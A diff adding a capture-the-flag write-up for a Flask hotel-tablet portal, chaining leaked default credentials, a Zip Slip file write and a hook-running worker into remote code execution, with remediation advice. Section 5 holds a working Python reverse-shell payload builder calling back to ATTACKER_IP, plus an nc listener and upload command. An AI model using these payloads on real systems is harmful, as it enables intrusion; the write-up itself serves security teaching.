@@ -1,0 +1,219 @@
+# Byte Lotus — Shoreline Display — TryHackMe Writeup
+
+**Difficulty:** Medium
+**Category:** Web Exploitation → Default Credentials → Zip Slip (Arbitrary File Write) → Remote Code Execution
+
+## Overview
+
+"Shoreline Display" is a Flask-based staff portal for managing themed
+content ("shells") shown on in-room hotel tablets. Default credentials
+leaked in an HTML comment on the login page provided initial access. The
+upload feature — which accepts a `.zip` "shell" containing a `shell.json`
+manifest and themed assets — extracted zip entries without sanitizing
+their paths, allowing arbitrary file writes outside the intended
+directory (Zip Slip). A companion "theme worker" process polls a `hooks/`
+directory and executes any Python file dropped there, so writing a
+malicious script into that directory via the traversal bug led directly
+to remote code execution.
+
+**Flag:** `THM{z1p_sl1pp3d_1nt0_a_sh3ll}`
+
+---
+
+## 1. Recon
+
+```bash
+nmap -sC -sV -p- TARGET
+```
+
+```
+22/tcp   open  ssh
+5000/tcp open  http    (Flask/Gunicorn — "Byte Lotus — Room Service")
+```
+
+## 2. Default Credentials via Source Comment
+
+Viewing the login page's HTML source revealed an internal IT comment left
+in production:
+
+```html
+<!--
+Byte Lotus // internal display-manager portal
+New on the floor team? IT seeds every property with the same starter
+login until you set your own:
+  user: concierge
+  pass: StayNoticed2024!
+(rotate it from Settings on first sign-in — most people forget)
+-->
+```
+
+```bash
+curl -s -c cookies.txt -X POST http://TARGET:5000/login \
+  -d 'username=concierge&password=StayNoticed2024!'
+```
+
+Logged in successfully — the "rotate it" reminder had clearly gone
+unheeded.
+
+## 3. Mapping the Upload Feature
+
+The dashboard exposed a single meaningful feature: uploading a `.zip`
+"shell" containing a `shell.json` manifest plus themed assets (`png jpg
+gif svg css json`). A note on the page hinted at automated processing:
+
+> A shell may include optional **automation hooks** — the theme worker
+> applies these for you shortly after the shell comes ashore.
+
+## 4. Confirming Zip Slip
+
+Reading `app.py` (obtained after gaining code execution, but the flaw is
+described here for clarity) showed the extraction logic:
+
+```python
+def extract_shell(zf, shell_dir):
+    os.makedirs(shell_dir, exist_ok=True)
+    written = []
+    for name in zf.namelist():
+        if name.endswith("/"):
+            continue
+        dest = os.path.join(shell_dir, name)
+        os.makedirs(os.path.dirname(dest), exist_ok=True)
+        with open(dest, "wb") as fh:
+            fh.write(zf.read(name))
+        written.append(name)
+    return written
+```
+
+`os.path.join(shell_dir, name)` performs no validation that `name` stays
+inside `shell_dir`. A zip entry named `../../static/proof.css` resolves
+outside the intended extraction folder — classic Zip Slip.
+
+**Proof of concept:**
+
+```python
+import json, zipfile
+
+manifest = {"name": "zipslip-proof", "assets": []}
+
+with zipfile.ZipFile("zipslip-proof.zip", "w") as archive:
+    archive.writestr("shell.json", json.dumps(manifest))
+    archive.writestr("../../static/zipslip-proof.css", "ZIP_SLIP_CONFIRMED\n")
+```
+
+```bash
+curl -s -b cookies.txt -X POST http://TARGET:5000/upload -F "shell=@zipslip-proof.zip"
+curl -s http://TARGET:5000/static/zipslip-proof.css
+# ZIP_SLIP_CONFIRMED
+```
+
+Arbitrary file write outside the shell's storage directory, confirmed via
+a file readable directly over HTTP.
+
+## 5. From File Write to Code Execution
+
+A separate systemd-managed process, `theme_worker.py`, polls a `hooks/`
+directory and executes anything found there:
+
+```python
+def run_pending_hooks():
+    for path in sorted(glob.glob(os.path.join(HOOKS_DIR, "*.py"))):
+        with open(path, "rb") as fh:
+            code = fh.read()
+        os.remove(path)
+        proc = subprocess.Popen(
+            [sys.executable, "-"],
+            stdin=subprocess.PIPE, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
+        )
+        proc.stdin.write(code)
+        proc.stdin.close()
+```
+
+Any `.py` file it finds gets piped straight into a Python interpreter and
+executed, then deleted. Using the same Zip Slip primitive to write a
+reverse-shell script into `hooks/` gives code execution as soon as the
+worker's next poll cycle runs (every ~20 seconds).
+
+**Payload builder:**
+
+```python
+import json, zipfile
+
+LHOST, LPORT = "ATTACKER_IP", 4444
+manifest = {"name": "shoreline-update", "assets": []}
+
+callback = f'''
+import os, pty, socket
+sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+sock.connect(({LHOST!r}, {LPORT}))
+for fd in (0, 1, 2):
+    os.dup2(sock.fileno(), fd)
+pty.spawn("/bin/bash")
+'''
+
+with zipfile.ZipFile("reverse-shell.zip", "w") as archive:
+    archive.writestr("shell.json", json.dumps(manifest))
+    archive.writestr("../../hooks/callback.py", callback)
+```
+
+```bash
+nc -lvnp 4444
+```
+
+```bash
+curl -s -b cookies.txt -X POST http://TARGET:5000/upload -F "shell=@reverse-shell.zip"
+```
+
+Within ~20 seconds, the theme worker picks up `hooks/callback.py`, runs
+it, and a reverse shell connects back as `roomservice`.
+
+## 6. Flag
+
+```bash
+cat /home/roomservice/flag.txt
+```
+
+```
+THM{}
+```
+
+The flag sat directly in the landing user's own home directory — no
+further privilege escalation was required for this room's objective.
+
+---
+
+## Attack Chain Summary
+
+| Step | Technique | Result |
+|---|---|---|
+| 1 | Read login page HTML source | Found default creds in an IT comment |
+| 2 | Logged in with `concierge` / `StayNoticed2024!` | Staff dashboard access |
+| 3 | Crafted a zip with a `../` traversal path in an entry name | Confirmed arbitrary file write (Zip Slip) |
+| 4 | Wrote a reverse-shell script into `hooks/` via the same bug | RCE when `theme_worker.py`'s poll loop executed it |
+| 5 | — | **Flag**, found directly in the landing user's home directory |
+
+## Root Causes / Remediation
+
+- **Default credentials left active in production**, and disclosed in a
+  source comment on top of that. Starter credentials should be
+  single-use/expiring, never hardcoded as a permanent fallback, and
+  never referenced in shipped HTML/JS.
+- **Zip Slip — unsanitized archive extraction.** Every extracted entry's
+  resolved path must be verified to stay inside the intended output
+  directory before writing, e.g.:
+  ```python
+  dest = os.path.realpath(os.path.join(shell_dir, name))
+  if not dest.startswith(os.path.realpath(shell_dir) + os.sep):
+      raise ValueError("path traversal detected")
+  ```
+  Python's own `zipfile.ZipFile.extractall()` has carried this exact
+  class of vulnerability historically — always validate archive member
+  paths regardless of which extraction method is used.
+- **A "theme worker" that blindly executes any file dropped in a
+  directory is excessive automation with no integrity check.** Automated
+  workers that execute code should only run signed/verified payloads,
+  never arbitrary files an unauthenticated-relative-to-the-worker upload
+  path can place on disk.
+- **Sensitive files stored in a predictable, non-isolated home
+  directory.** Flags/secrets for a service account should not sit
+  alongside files that a web-facing upload vulnerability could plausibly
+  reach.
